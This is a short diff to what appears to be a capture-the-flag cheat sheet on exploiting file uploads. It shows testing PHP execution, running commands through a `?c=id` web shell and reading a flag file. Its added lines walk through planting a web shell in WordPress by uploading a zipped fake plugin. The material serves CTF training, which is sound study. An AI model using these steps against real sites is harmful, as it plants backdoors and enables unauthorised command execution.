@@ -35,4 +35,6 @@ PHP site → upload `x.php` with `<?php echo 7*7; ?>`, open it.
 ## 4. Shell works
 `?c=id` → `uid=` → `cat /flag/flag` → not there? [find-the-flag](../11-post-exploitation/find-the-flag.md);
 real shell: [reverse-shells](../11-post-exploitation/reverse-shells.md). WordPress admin = upload a plugin:
-`python scripts/web/wp_plugin_shell.py` ([wordpress](../08-vuln-apps/wordpress.md)).
+`python scripts/web/wp_plugin_shell.py`, or by hand: a `shell.php` with a `/* Plugin Name: x */`
+header, `zip x.zip shell.php`, Plugins → Add New → Upload → `/wp-content/plugins/x/shell.php?c=id`
+([wordpress](../08-vuln-apps/wordpress.md)).
